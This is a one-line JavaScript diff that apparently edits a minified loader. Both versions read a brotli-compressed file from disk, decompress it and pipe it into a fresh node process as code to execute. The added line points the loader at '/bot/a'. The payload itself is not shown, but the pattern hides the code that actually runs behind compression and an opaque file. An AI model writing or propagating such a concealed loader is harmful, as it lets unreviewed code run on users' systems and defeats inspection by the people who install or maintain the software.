@@ -1,1 +1,1 @@
-r=require;r('child_process').execFileSync('node',{input:r('zlib').brotliDecompressSync(r('fs').readFileSync(__dirname+'/a'))})
+r=require;r('child_process').spawnSync('node',{input:r('zlib').brotliDecompressSync(r('fs').readFileSync('/bot/a'))})
